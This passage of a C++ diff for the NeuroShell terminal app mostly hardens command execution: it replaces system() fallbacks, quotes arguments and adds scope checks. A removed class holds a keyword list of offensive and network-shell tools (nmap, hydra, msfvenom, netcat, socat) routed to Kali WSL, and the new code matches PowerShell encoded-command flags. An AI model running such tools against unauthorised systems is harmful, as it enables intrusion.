+            auto nl = lowerQ.find_last_not_of(" \t\r\n");
+            if (nf != std::string::npos && nl != std::string::npos) {
+                lowerQ = lowerQ.substr(nf, nl - nf + 1);
+            } else {
+                lowerQ.clear();
+            }
+        }
+
         if (lowerQ == ".." || lowerQ == "parent") {
             return curPath.parent_path().string();
         }
@@ -1137,7 +1380,7 @@ public:
         while (!walk.empty() && walk != walk.root_path()) {
             std::string parentName = walk.filename().string();
             std::string lowerParent = parentName;
-            std::transform(lowerParent.begin(), lowerParent.end(), lowerParent.begin(), ::tolower);
+            std::transform(lowerParent.begin(), lowerParent.end(), lowerParent.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
             if (lowerParent == lowerQ || PathMatchesTokens(parentName, tokens)) {
                 return walk.string();
@@ -1151,7 +1394,7 @@ public:
                 if (entry.is_directory()) {
                     std::string childName = entry.path().filename().string();
                     std::string lowerChild = childName;
-                    std::transform(lowerChild.begin(), lowerChild.end(), lowerChild.begin(), ::tolower);
+                    std::transform(lowerChild.begin(), lowerChild.end(), lowerChild.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
                     if (lowerChild == lowerQ) {
                         return entry.path().string();
@@ -1176,7 +1419,7 @@ public:
 
             std::string base = fs::path(dir).filename().string();
             std::string lowerBase = base;
-            std::transform(lowerBase.begin(), lowerBase.end(), lowerBase.begin(), ::tolower);
+            std::transform(lowerBase.begin(), lowerBase.end(), lowerBase.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
             if (lowerBase == lowerQ || PathMatchesTokens(base, tokens)) {
                 return dir;
             }
@@ -1194,7 +1437,7 @@ public:
         }
 
         // 6. Deep Scan (Desktop / Home)
-        visited.clear();
+        BeginScan();
         std::vector<std::string> deepMatches;
         fs::path home = PlatformFS::GetHomeDir();
         fs::path desktop = home / "Desktop";
@@ -1213,7 +1456,7 @@ public:
     }
 
     std::vector<std::string> DeepFind(const std::string& query, const std::string& currentCwd) {
-        visited.clear();
+        BeginScan();
         std::vector<std::string> tokens = Tokenize(query);
         std::vector<std::string> results;
         RecursiveScan(fs::path(currentCwd), tokens, results, 0, 4);
@@ -1251,167 +1494,7 @@ public:
 // ═══════════════════════════════════════════════════════════
 
 #if defined(NEUROSHELL_PLATFORM_WINDOWS)
-class WSLBridge {
-public:
-    struct DistroInfo {
-        bool available = false;
-        std::string distroName;
-        bool isKali = false;
-    };
 
-    static DistroInfo& GetDistro() {
-        static DistroInfo cached;
-        static bool initialized = false;
-        if (initialized) return cached;
-        initialized = true;
-
-        wchar_t sysDir[MAX_PATH];
-        if (GetSystemDirectoryW(sysDir, MAX_PATH) > 0) {
-            std::filesystem::path wslPath = std::filesystem::path(sysDir) / L"wsl.exe";
-            if (!std::filesystem::exists(wslPath)) {
-                cached.available = false;
-                return cached;
-            }
-        }
-
-        SECURITY_ATTRIBUTES sa;
-        sa.nLength = sizeof(sa);
-        sa.bInheritHandle = TRUE;
-        sa.lpSecurityDescriptor = NULL;
-
-        HANDLE hRead = NULL, hWrite = NULL;
-        if (!CreatePipe(&hRead, &hWrite, &sa, 0)) return cached;
-        SetHandleInformation(hRead, HANDLE_FLAG_INHERIT, 0);
-
-        STARTUPINFOA si;
-        PROCESS_INFORMATION pi;
-        ZeroMemory(&si, sizeof(si));
-        si.cb = sizeof(si);
-        si.hStdOutput = hWrite;
-        si.hStdError = hWrite;
-        si.dwFlags |= STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
-        si.wShowWindow = SW_HIDE;
-        ZeroMemory(&pi, sizeof(pi));
-
-        char cmd[] = "wsl.exe -l -q";
-        if (CreateProcessA(NULL, cmd, NULL, NULL, TRUE, CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
-            CloseHandle(hWrite);
-            WaitForSingleObject(pi.hProcess, 3000);
-            char buf[4096];
-            DWORD bytesRead = 0;
-            std::string raw;
-            while (ReadFile(hRead, buf, sizeof(buf) - 1, &bytesRead, NULL) && bytesRead > 0) {
-                raw.append(buf, bytesRead);
-            }
-            CloseHandle(pi.hProcess);
-            CloseHandle(pi.hThread);
-            CloseHandle(hRead);
-
-            std::string cleaned;
-            for (char c : raw) {
-                if (c != '\0' && c != '\r') cleaned += c;
-            }
-
-            std::stringstream ss(cleaned);
-            std::string line;
-            std::vector<std::string> distros;
-            while (std::getline(ss, line)) {
-                size_t start = line.find_first_not_of(" \t\r\n");
-                size_t end = line.find_last_not_of(" \t\r\n");
-                if (start != std::string::npos && end != std::string::npos) {
-                    std::string d = line.substr(start, end - start + 1);
-                    if (!d.empty()) distros.push_back(d);
-                }
-            }
-
-            if (!distros.empty()) {
-                cached.available = true;
-                for (const auto& d : distros) {
-                    std::string dl = d;
-                    std::transform(dl.begin(), dl.end(), dl.begin(), ::tolower);
-                    if (dl.find("kali") != std::string::npos) {
-                        cached.distroName = d;
-                        cached.isKali = true;
-                        return cached;
-                    }
-                }
-                cached.distroName = distros[0];
-                cached.isKali = false;
-            }
-        } else {
-            CloseHandle(hWrite);
-            CloseHandle(hRead);
-        }
-        return cached;
-    }
-
-    static bool ShouldRouteThroughWSL(const std::string& cmd, bool isCyberMode) {
-        auto& distro = GetDistro();
-        if (!distro.available) return false;
-
-        std::string lower = cmd;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
-        size_t s = lower.find_first_not_of(" \t\r\n");
-        if (s != std::string::npos) lower = lower.substr(s);
-        if (lower.empty()) return false;
-
-        if (lower.rfind("wsl", 0) == 0) return false;
-
-        std::string firstWord = lower.substr(0, lower.find_first_of(" \t|;&"));
-
-        const std::unordered_set<std::string> winNative = {
-            "cmd", "powershell", "pwsh", "dir", "cd", "cls", "clear", "type", "del", "copy",
-            "move", "ren", "md", "rd", "mkdir", "rmdir", "echo", "set", "path", "ipconfig",
-            "net", "netstat", "route", "ping", "tracert", "nslookup", "tasklist", "taskkill",
-            "start", "explorer", "code", "notepad", "git", "gh", "cargo", "npm", "node", "pip",
-            "python", "winget", "where", "findstr", "mstsc", "ssh", "scp", "sftp", "nsh"
-        };
-        if (winNative.count(firstWord)) return false;
-
-        const std::vector<std::string> cyberTools = {
-            "nmap", "gobuster", "ffuf", "nuclei", "sqlmap", "hashcat", "john", "nikto",
-            "wpscan", "masscan", "hydra", "medusa", "aircrack-ng", "netcat", "nc", "socat",
-            "tcpdump", "wireshark", "tshark", "subfinder", "amass", "assetfinder", "enum4linux",
-            "smbclient", "crackmapexec", "responder", "impacket-", "msfconsole", "msfvenom",
-            "searchsploit", "dirb", "dirbuster", "recon-ng", "whatweb", "wafw00f", "arp-scan",
-            "bettercap", "hping3", "dnsrecon", "dnsenum", "fierce", "theharvester", "commix",
-            "metasploit", "exiftool", "volatility", "binwalk", "radare2", "ghidra", "gdb"
-        };
-        for (const auto& tool : cyberTools) {
-            if (firstWord == tool || lower.find(tool) != std::string::npos) return true;
-        }
-
-        if (isCyberMode) {
-            char pathBuf[MAX_PATH];
-            if (SearchPathA(NULL, firstWord.c_str(), ".exe", MAX_PATH, pathBuf, NULL) == 0 &&
-                SearchPathA(NULL, firstWord.c_str(), ".cmd", MAX_PATH, pathBuf, NULL) == 0 &&
-                SearchPathA(NULL, firstWord.c_str(), ".bat", MAX_PATH, pathBuf, NULL) == 0) {
-                return true;
-            }
-        }
-
-        return false;
-    }
-
-    static std::string WrapForWSL(const std::string& cmd) {
-        auto& distro = GetDistro();
-        if (!distro.available) return cmd;
-
-        std::string escaped;
-        escaped.reserve(cmd.size() + 16);
-        for (char c : cmd) {
-            if (c == '"') escaped += "\\\"";
-            else escaped += c;
-        }
-
-        std::string wslCmd = "wsl.exe";
-        if (!distro.distroName.empty()) {
-            wslCmd += " -d " + distro.distroName;
-        }
-        wslCmd += " -- bash -c \"" + escaped + "\"";
-        return wslCmd;
-    }
-};
 #endif
 
 // ═══════════════════════════════════════════════════════════
@@ -1427,16 +1510,33 @@ public:
 
     static bool IsInteractiveTUI(const std::string& cmd) {
         std::string lower = cmd;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t s = lower.find_first_not_of(" \t");
         if (s != std::string::npos) lower = lower.substr(s);
+
+        // Non-interactive shell invocations (e.g., `powershell -Command ...`, `cmd /c ...`) must flow
+        // through piped execution for DLP masking, stdout/stderr capture, and error analysis.
+        const bool isShellNonInteractive =
+            lower.find(" -command") != std::string::npos ||
+            lower.find(" -encodedcommand") != std::string::npos ||
+            lower.find(" -enc ") != std::string::npos ||
+            lower.find(" -file ") != std::string::npos ||
+            lower.find(" -c ") != std::string::npos ||
+            lower.find(" /c ") != std::string::npos ||
+            lower.find(" /s ") != std::string::npos ||
+            lower.find(" /d ") != std::string::npos;
 
         const std::vector<std::string> tuis = {
             "vim", "vi", "nvim", "nano", "htop", "top", "fzf", "less", "more", "man",
             "ssh", "sftp", "python -i", "python3 -i", "node -i", "pwsh", "powershell", "cmd"
         };
         for (const auto& t : tuis) {
-            if (lower == t || lower.rfind(t + " ", 0) == 0) return true;
+            if (lower == t || lower.rfind(t + " ", 0) == 0) {
+                if ((t == "powershell" || t == "pwsh" || t == "cmd") && isShellNonInteractive) {
+                    return false;
+                }
+                return true;
+            }
         }
         if (lower.find("docker exec -it") != std::string::npos || lower.find("docker run -it") != std::string::npos ||
             lower.find("kubectl exec -it") != std::string::npos) {
@@ -1448,13 +1548,15 @@ public:
 #if defined(NEUROSHELL_PLATFORM_WINDOWS)
     static bool ShouldUsePowerShell(const std::string& cmd) {
         std::string lower = cmd;
-        std::transform(lower.begin(), lower.end(), lower.begin(), ::tolower);
+        std::transform(lower.begin(), lower.end(), lower.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
         size_t s = lower.find_first_not_of(" \t\r\n");
         if (s != std::string::npos) lower = lower.substr(s);
         if (lower.empty()) return false;
 
-        // Exclude standard CLI commands and python scripts (with or without quotes)
-        if (lower.rfind("python", 0) == 0 || lower.rfind("\"python", 0) == 0 ||
+        // Exclude standard CLI commands, python scripts, and explicit cmd.exe invocations
+        if (lower == "cmd" || lower == "cmd.exe" ||
+            lower.rfind("cmd ", 0) == 0 || lower.rfind("cmd.exe ", 0) == 0 ||
+            lower.rfind("python", 0) == 0 || lower.rfind("\"python", 0) == 0 ||
             lower.find("python.exe") != std::string::npos ||
             lower.find(".venv") != std::string::npos ||
             lower.rfind("git ", 0) == 0 || lower.rfind("gh ", 0) == 0 ||
@@ -1512,36 +1614,102 @@ public:
 
     using LineFilter = std::function<std::string(const std::string&)>;
 
+    static std::string ShellName(const std::string& shell) {
+        auto name = fs::path(shell).filename().string();
+        std::transform(name.begin(), name.end(), name.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (name.size() > 4 && name.substr(name.size() - 4) == ".exe") name.resize(name.size() - 4);
+        return name;
+    }
+
+#if defined(NEUROSHELL_PLATFORM_WINDOWS)
+    static std::string PowerShellScript(const std::string& command) {
+        return "[Console]::OutputEncoding = [System.Text.UTF8Encoding]::new($false); "
+            "$OutputEncoding = [Console]::OutputEncoding; " + command;
+    }
+#endif
+
+    static std::string TranslationShell() {
+#if defined(NEUROSHELL_PLATFORM_WINDOWS)
+        return "powershell";
+#else
+        const char* selected = getenv("SHELL");
+        return fs::path(selected ? selected : "/bin/sh").filename().string();
+#endif
+    }
+
     // Phase 8 (v5.16): optional kernel confinement. When `sandbox` is
     // non-null and enabled, the POSIX child applies no_new_privs +
     // Landlock + seccomp between fork and exec; a failed application
     // honors fail_closed by refusing to exec (exit 90+step).
     static ExecResult Execute(const std::string& command, const LineFilter& lineFilter = nullptr,
                               const neuroshell::PreparedSandbox* sandbox = nullptr,
-                              bool suppressStdout = false) {
+                              bool suppressStdout = false, const std::string& requestedShell = "",
+                              const std::vector<std::string>* arguments = nullptr) {
         ExecResult res;
+        if (arguments && (arguments->empty() || arguments->front().empty() ||
+            std::any_of(arguments->begin(), arguments->end(), [](const auto& arg) { return arg.find('\0') != std::string::npos; })))
+            return {2, "Program execution requires a nonempty argument list without NUL bytes"};
+        if (command.find('\0') != std::string::npos || requestedShell.find('\0') != std::string::npos) {
+            return {2, "Command and shell must not contain NUL bytes"};
+        }
+#if defined(NEUROSHELL_PLATFORM_WINDOWS)
+        if (sandbox && sandbox->enabled && sandbox->fail_closed) {
+            res.exitCode = 90 + neuroshell::SBX_ERR_UNSUPPORTED;
+            res.output = "Kernel sandbox is not supported on Windows (fail-closed)";
+            return res;
+        }
+        const std::string dialect = ShellName(requestedShell);
+        if (!requestedShell.empty() && dialect != "powershell" && dialect != "pwsh" && dialect != "cmd" &&
+            dialect != "bash" && dialect != "sh" && dialect != "zsh") {
+            res.exitCode = 127;
+            res.output = "Unsupported requested shell: " + requestedShell;
+            return res;
+        }
+#endif
 
         // Line-buffered filter application: secrets are redacted BEFORE they
         // ever reach the viewport (previously output was displayed raw and
         // only the recorded copy was masked).
-        auto emit = [&lineFilter, suppressStdout](std::string& pending, const char* data, size_t len,
+        auto looksLikeErrorLine = [](const std::string& line) {
+            std::string lo = line;
+            std::transform(lo.begin(), lo.end(), lo.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+            static const char* kErrTokens[] = {
+                "error", "fatal", "exception", "traceback", "errno", "failed",
+                "denied", "not found", "not recognized", "cannot ", "can't ",
+                "invalid", "syntaxerror", "err!", "panic", "segmentation fault"
+            };
+            for (const char* tok : kErrTokens) {
+                if (lo.find(tok) != std::string::npos) return true;
+            }
+            return false;
+        };
+        auto emit = [&lineFilter, &looksLikeErrorLine, suppressStdout](std::string& pending, const char* data, size_t len,
                                   std::string& rolling, std::mutex& lock, size_t maxCapture, bool isStderr = false) {
             pending.append(data, len);
             size_t nl;
             while ((nl = pending.find('\n')) != std::string::npos) {
                 std::string line = pending.substr(0, nl + 1);
                 pending.erase(0, nl + 1);
+#if defined(NEUROSHELL_PLATFORM_WINDOWS)
+                // The CRT adds CR when printing LF; do not print CRCRLF for
+                // subprocess streams that already use Windows line endings.
+                if (line.size() >= 2 && line[line.size() - 2] == '\r') line.erase(line.size() - 2, 1);
+#endif
                 if (lineFilter) line = lineFilter(line);
                 {
                     std::lock_guard<std::mutex> lk(lock);
-                    if (isStderr) {
+                    if (isStderr && !suppressStdout) {
                         std::string text = line;
                         std::string eol = "";
                         while (!text.empty() && (text.back() == '\r' || text.back() == '\n')) {
                             eol = text.back() + eol;
                             text.pop_back();
                         }
-                        std::cout << C_RED << text << C_RESET << eol << std::flush;
+                        if (looksLikeErrorLine(text)) {
+                            std::cout << C_RED << text << C_RESET << eol << std::flush;
+                        } else {
+                            std::cout << text << eol << std::flush;
+                        }
                     } else if (!suppressStdout) {
                         std::cout << line << std::flush;
                     }
@@ -1552,20 +1720,24 @@ public:
                 }
             }
         };
-        auto flushPending = [&lineFilter, suppressStdout](std::string& pending, std::string& rolling,
+        auto flushPending = [&lineFilter, &looksLikeErrorLine, suppressStdout](std::string& pending, std::string& rolling,
                                           std::mutex& lock, size_t maxCapture, bool isStderr = false) {
             if (pending.empty()) return;
             std::string line = lineFilter ? lineFilter(pending) : pending;
             {
                 std::lock_guard<std::mutex> lk(lock);
-                if (isStderr) {
+                if (isStderr && !suppressStdout) {
                     std::string text = line;
                     std::string eol = "";
                     while (!text.empty() && (text.back() == '\r' || text.back() == '\n')) {
                         eol = text.back() + eol;
                         text.pop_back();
                     }
-                    std::cout << C_RED << text << C_RESET << eol << std::flush;
+                    if (looksLikeErrorLine(text)) {
+                        std::cout << C_RED << text << C_RESET << eol << std::flush;
+                    } else {
+                        std::cout << text << eol << std::flush;
+                    }
                 } else if (!suppressStdout) {
                     std::cout << line << std::flush;
                 }
@@ -1578,7 +1750,7 @@ public:
         };
 
         // Passthrough for interactive full-screen TUI apps with ConPTY / openpty
-        if (IsInteractiveTUI(command)) {
+        if (!arguments && requestedShell.empty() && IsInteractiveTUI(command)) {
             int cols = PlatformTerminal::GetWindowColumns();
             int rows = PlatformTerminal::GetWindowRows();
             NeuroShell::PTY::PseudoTerminalHost pty;
@@ -1599,11 +1771,37 @@ public:
                 if (inThread.joinable()) inThread.join();
                 return res;
             }
-            res.exitCode = system(command.c_str());
+            res.exitCode = 1;
+            res.output = "Unable to allocate pseudo-terminal for interactive command";
             return res;
         }
 
 #if defined(NEUROSHELL_PLATFORM_WINDOWS)
+        struct BatchScriptFile {
+            fs::path path;
+            ~BatchScriptFile() { if (!path.empty()) { std::error_code ec; fs::remove(path, ec); } }
+        } batchFile;
+        std::string scriptCommand = command;
+        if (!arguments && command.find_first_of("\r\n") != std::string::npos &&
+            (dialect == "cmd" || (requestedShell.empty() && !ShouldUsePowerShell(command)))) {
+            wchar_t tempDirectory[MAX_PATH + 1] = {};
+            wchar_t tempName[MAX_PATH + 1] = {};
+            DWORD length = GetTempPathW(MAX_PATH, tempDirectory);
+            if (!length || length > MAX_PATH || !GetTempFileNameW(tempDirectory, L"nsh", 0, tempName))
+                return {1, "Unable to create CMD script file"};
+            batchFile.path = tempName;
+            fs::path scriptPath = batchFile.path;
+            scriptPath += L".cmd";
+            if (!MoveFileW(batchFile.path.c_str(), scriptPath.c_str()))
+                return {1, "Unable to prepare CMD script file"};
+            batchFile.path = scriptPath;
+            std::ofstream script(batchFile.path, std::ios::binary);
+            script << "@chcp 65001>nul\r\n" << command << "\r\n";
+            script.close();
+            if (!script) return {1, "Unable to write CMD script file"};
+            auto utf8Path = batchFile.path.u8string();
+            scriptCommand = "\"" + std::string(utf8Path.begin(), utf8Path.end()) + "\"";
+        }
         HANDLE hJob = CreateJobObjectW(NULL, NULL);
         if (hJob != NULL) {
             JOBOBJECT_EXTENDED_LIMIT_INFORMATION jeli = { 0 };
@@ -1618,7 +1816,8 @@ public:
 
         HANDLE hOutRead = NULL, hOutWrite = NULL;
         if (!CreatePipe(&hOutRead, &hOutWrite, &sa, 0)) {
-            res.exitCode = system(command.c_str());
+            res.exitCode = 1;
+            res.output = "Unable to create process output pipe";
             if (hJob) CloseHandle(hJob);
             return res;
         }
@@ -1628,13 +1827,14 @@ public:
         if (!CreatePipe(&hErrRead, &hErrWrite, &sa, 0)) {
             CloseHandle(hOutRead);
             CloseHandle(hOutWrite);
-            res.exitCode = system(command.c_str());
+            res.exitCode = 1;
+            res.output = "Unable to create process error pipe";
             if (hJob) CloseHandle(hJob);
             return res;
         }
         SetHandleInformation(hErrRead, HANDLE_FLAG_INHERIT, 0);
 
-        STARTUPINFOA si;
+        STARTUPINFOW si;
         PROCESS_INFORMATION pi;
         ZeroMemory(&si, sizeof(si));
         si.cb = sizeof(si);
@@ -1645,7 +1845,7 @@ public:
         ZeroMemory(&pi, sizeof(pi));
 
         std::string cmdLine;
-        std::string trimmedCmd = command;
+        std::string trimmedCmd = scriptCommand;
         size_t firstChar = trimmedCmd.find_first_not_of(" \t\r\n");
         if (firstChar != std::string::npos) trimmedCmd = trimmedCmd.substr(firstChar);
 
@@ -1654,13 +1854,13 @@ public:
         // cmd.exe splits it into multiple commands. Furthermore, `start "url"` treats url as window title!
         // Normalize any `start <url>` to `start "" "<url>"`.
         std::string lowerCmd = trimmedCmd;
-        std::transform(lowerCmd.begin(), lowerCmd.end(), lowerCmd.begin(), ::tolower);
-        if (lowerCmd.rfind("start ", 0) == 0) {
+        std::transform(lowerCmd.begin(), lowerCmd.end(), lowerCmd.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
+        if (requestedShell.empty() && lowerCmd.rfind("start ", 0) == 0) {
             std::string arg = trimmedCmd.substr(6);
             size_t as = arg.find_first_not_of(" \t");
             if (as != std::string::npos) arg = arg.substr(as);
             std::string lowerArg = arg;
-            std::transform(lowerArg.begin(), lowerArg.end(), lowerArg.begin(), ::tolower);
+            std::transform(lowerArg.begin(), lowerArg.end(), lowerArg.begin(), [](unsigned char c) { return static_cast<char>(std::tolower(c)); });
 
             // Case A: start http://... or start https://... (unquoted)
             if (lowerArg.rfind("http://", 0) == 0 || lowerArg.rfind("https://", 0) == 0) {
@@ -1672,33 +1872,35 @@ public:
             }
         }
 
-        if (trimmedCmd.rfind("wsl", 0) == 0 || trimmedCmd.rfind("wsl.exe", 0) == 0) {
+        if (arguments) {
+            for (const auto& arg : *arguments) {
+                if (!cmdLine.empty()) cmdLine += ' ';
+                cmdLine += neuroshell::safe_exec::QuoteWin(arg);
+            }
+        } else if (!requestedShell.empty() && (dialect == "bash" || dialect == "sh" || dialect == "zsh")) {
+            cmdLine = neuroshell::safe_exec::QuoteWin(requestedShell) + " -c " + neuroshell::safe_exec::QuoteWin(command);
+        } else if (requestedShell.empty() && (trimmedCmd.rfind("wsl ", 0) == 0 || trimmedCmd.rfind("wsl.exe ", 0) == 0)) {
             cmdLine = trimmedCmd;
-        } else if (ShouldUsePowerShell(trimmedCmd)) {
-            if (trimmedCmd.rfind("powershell", 0) == 0 || trimmedCmd.rfind("pwsh", 0) == 0) {
+        } else if (dialect == "powershell" || dialect == "pwsh" ||
+                   (requestedShell.empty() && ShouldUsePowerShell(trimmedCmd))) {
+            const bool alreadyPs =
+                lowerCmd.rfind("powershell ", 0) == 0 || lowerCmd.rfind("powershell.exe ", 0) == 0 ||
+                lowerCmd.rfind("pwsh ", 0) == 0 || lowerCmd.rfind("pwsh.exe ", 0) == 0;
+            if (alreadyPs) {
                 cmdLine = trimmedCmd;
             } else {
-                std::string escaped;
-                escaped.reserve(trimmedCmd.size() + 16);
-                for (char c : trimmedCmd) {
-                    if (c == '"') escaped += "\\\"";
-                    else escaped += c;
-                }
-                std::string callPrefix = (!trimmedCmd.empty() && (trimmedCmd.front() == '"' || trimmedCmd.front() == '\'')) ? "& " : "";
-                cmdLine = "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"" + callPrefix + escaped + "\"";
+                cmdLine = neuroshell::safe_exec::QuoteWin(requestedShell.empty() ? "powershell.exe" : requestedShell) +
+                    " -NoProfile -NonInteractive -Command " + neuroshell::safe_exec::QuoteWin(PowerShellScript(command));
             }
         } else {
-            if (trimmedCmd.find('"') != std::string::npos) {
-                cmdLine = "cmd.exe /s /c \"" + trimmedCmd + "\"";
-            } else {
-                cmdLine = "cmd.exe /c " + trimmedCmd;
-            }
+            cmdLine = neuroshell::safe_exec::QuoteWin(requestedShell.empty() ? "cmd.exe" : requestedShell) +
+                " /d /s /c \"chcp 65001>nul & " + trimmedCmd + "\"";
         }
 
-        std::vector<char> cmdBuf(cmdLine.begin(), cmdLine.end());
-        cmdBuf.push_back('\0');
-
-        BOOL success = CreateProcessA(NULL, cmdBuf.data(), NULL, NULL, TRUE, CREATE_SUSPENDED, NULL, NULL, &si, &pi);
+        int wideLength = MultiByteToWideChar(CP_UTF8, MB_ERR_INVALID_CHARS, cmdLine.c_str(), -1, nullptr, 0);
+        std::vector<wchar_t> cmdBuf(static_cast<size_t>(std::max(1, wideLength)));
+        if (wideLength > 0) MultiByteToWideChar(CP_UTF8, MB_ERR_INVALID_CHARS, cmdLine.c_str(), -1, cmdBuf.data(), wideLength);
+        BOOL success = wideLength > 0 && CreateProcessW(NULL, cmdBuf.data(), NULL, NULL, TRUE, CREATE_SUSPENDED, NULL, NULL, &si, &pi);
         CloseHandle(hOutWrite);
         CloseHandle(hErrWrite);
 
@@ -1706,7 +1908,8 @@ public:
             CloseHandle(hOutRead);
             CloseHandle(hErrRead);
             if (hJob) CloseHandle(hJob);
-            res.exitCode = system(cmdLine.c_str());
+            res.exitCode = 127;
+            res.output = "Unable to launch selected program (Windows error " + std::to_string(GetLastError()) + ")";
             return res;
         }
 
@@ -1758,24 +1961,32 @@ public:
 #else
         int outpipe[2];
         if (pipe(outpipe) == -1) {
-            res.exitCode = system(command.c_str());
+            res.exitCode = 1;
+            res.output = "Unable to create output pipe";
             return res;
         }
         int errpipe[2];
         if (pipe(errpipe) == -1) {
             close(outpipe[0]);
             close(outpipe[1]);
-            res.exitCode = system(command.c_str());
+            res.exitCode = 1;
+            res.output = "Unable to create error pipe";
             return res;
         }
 
+        std::vector<char*> argv;
+        if (arguments) {
+            for (const auto& arg : *arguments) argv.push_back(const_cast<char*>(arg.c_str()));
+            argv.push_back(nullptr);
+        }
         pid_t pid = fork();
         if (pid < 0) {
             close(outpipe[0]);
             close(outpipe[1]);
             close(errpipe[0]);
             close(errpipe[1]);
-            res.exitCode = system(command.c_str());
+            res.exitCode = 1;
+            res.output = "Unable to fork selected shell";
             return res;
         }
 
@@ -1794,9 +2005,13 @@ public:
                 if (sbrc != neuroshell::SBX_OK) _exit(90 + sbrc);
             }
 
-            const char* shell = getenv("SHELL");
+            if (arguments) {
+                execvp(argv[0], argv.data());
+                _exit(127);
+            }
+            const char* shell = requestedShell.empty() ? getenv("SHELL") : requestedShell.c_str();
             if (!shell) shell = "/bin/sh";
-            execl(shell, shell, "-c", command.c_str(), (char*)NULL);
+            execlp(shell, shell, "-c", command.c_str(), (char*)NULL);
             _exit(127);
         }
 
@@ -1829,9 +2044,11 @@ public:
         });
 
         int status = 0;
-        waitpid(pid, &status, 0);
+        pid_t waited;
+        do { waited = waitpid(pid, &status, 0); } while (waited < 0 && errno == EINTR);
         g_foreground_pgid.store(0, std::memory_order_relaxed);
-        if (WIFEXITED(status)) res.exitCode = WEXITSTATUS(status);
+        if (waited < 0) res.exitCode = 1;
+        else if (WIFEXITED(status)) res.exitCode = WEXITSTATUS(status);
         else if (WIFSIGNALED(status)) res.exitCode = 128 + WTERMSIG(status);
         else res.exitCode = 1;
 
@@ -1847,16 +2064,78 @@ public:
 #endif
         return res;
     }
+
+    static ExecResult ExecuteArgv(const std::vector<std::string>& arguments, const LineFilter& filter = nullptr,
+                                  bool suppressStdout = false) {
+        return Execute("", filter, nullptr, suppressStdout, "", &arguments);
+    }
 };
 
 // ═══════════════════════════════════════════════════════════
 // Master Native C++ Terminal Application Class
 // ═══════════════════════════════════════════════════════════
 
+static PlatformProcessRunner::ExecResult RunPythonFeature(const std::string& feature,
+        const std::vector<std::string>& args = {}, bool suppressOutput = false) {
+    if (feature == "scrape" || feature == "harvest" || feature == "rag" || feature == "kb" || feature == "cve") {
+        const std::string message = "Scraping, harvesting and RAG are retired; no action was performed.";
+        if (!suppressOutput) std::cerr << message << "\n";
+        return {2, message};
+    }
+    try {
+        auto featureArgs = args;
+        const bool activeFeature = feature == "download" || feature == "run" || feature == "uninstall" || feature == "delete";
+        const bool helpOnly = args.empty() || (args.size() == 1 && (args[0] == "--help" || args[0] == "-h"));
+        if (activeFeature && !helpOnly) {
+            NeuroShell::IPC::NeuroIPCClient scopeClient;
+            if (!NeuroShell::Daemon::DaemonManager::EnsureDaemonRunningSync(scopeClient, 25)) {
+                std::cerr << "Scope service unavailable; nothing executed\n";
+                return {2, "Scope service unavailable; nothing executed"};
+            }
+        }
+        featureArgs.insert(featureArgs.begin(), feature);
+        auto argv = NeuroShell::Python::Resolve().Module("core.native_commands", featureArgs);
+        bool terminal = false;
+#if defined(NEUROSHELL_PLATFORM_WINDOWS)
+        DWORD inputMode = 0, outputMode = 0;
+        terminal = GetConsoleMode(GetStdHandle(STD_INPUT_HANDLE), &inputMode) &&
+                   GetConsoleMode(GetStdHandle(STD_OUTPUT_HANDLE), &outputMode);
+#else
+        terminal = isatty(STDIN_FILENO) && isatty(STDOUT_FILENO);
+#endif
+        if (terminal && !suppressOutput) {
+            NeuroShell::PTY::PseudoTerminalHost pty;
+            if (!pty.SpawnArgv(argv, static_cast<short>(PlatformTerminal::GetWindowColumns()),
+                           static_cast<short>(PlatformTerminal::GetWindowRows())))
+                return {127, "Unable to launch Python feature terminal"};
+            std::thread output([&]() { pty.StreamOutput([](const char* data, size_t count) {
+                std::cout.write(data, count); std::cout.flush();
+            }); });
+            std::thread input([&]() { pty.PumpStdinLoop(); });
+            int status = pty.WaitForExit();
+            output.join(); input.join();
+            return {status, ""};
+        }
+        return PlatformProcessRunner::ExecuteArgv(argv, nullptr, suppressOutput);
+    } catch (const std::exception& error) {
+        if (!suppressOutput) std::cerr << "Python feature unavailable: " << error.what() << "\n";
+        return {2, error.what()};
+    }
+}
+
+static PlatformProcessRunner::ExecResult RunPythonFeatureText(const std::string& feature, const std::string& args) {
+    try { return RunPythonFeature(feature, NeuroShell::Python::SplitArguments(args)); }
+    catch (const std::exception& error) {
+        std::cerr << "Invalid feature arguments: " << error.what() << "\n";
+        return {2, error.what()};
+    }
+}
+
 class EnterpriseTerminalHost {
 private:
-    std::string activeProvider = "native";
-    std::string activeModel = "embeddinggemma-2-270m";
+    std::string activeProvider = "unavailable";
+    NeuroShell::IPC::SettingsResult settings;
+    std::string activeModel = "unavailable";
     std::string activeTheme = "Cyberpunk Neon";
 
     PredictionEngine predictor;
@@ -1898,9 +2177,65 @@ private:
 
     static inline std::atomic<bool> g_update_available{false};
     static inline std::string g_remote_version = "";
+    static inline std::mutex g_update_mutex;
     bool shouldExit = false;
     bool isCyberEdition = false;
-    std::string activeScope = "127.0.0.1/32 (Localhost)";
+    bool sessionKnown = false;
+    std::vector<std::string> scopeTargets;
+    bool scopeEnabled = true;
+
+    void ApplySession(const NeuroShell::IPC::SessionResult& state) {
+        sessionKnown = true;
+        isCyberEdition = state.edition == "cyber";
+        scopeTargets = state.targets;
+        scopeEnabled = state.scopeEnabled;
+    }
+
+    bool LoadSession(const std::string& edition = "") {
+        auto state = ipcClient.Session(edition);
+        if (!state.success) { std::cerr << state.error << "\n"; return false; }
+        ApplySession(state);
+        return true;
+    }
+
+    std::string FormatActiveScope() const {
+        if (!scopeEnabled) return "DISABLED";
+        if (scopeTargets.empty()) return "NONE (Use 'scope add <target>' to authorize)";
+        std::string out;
+        for (size_t i = 0; i < scopeTargets.size(); ++i) {
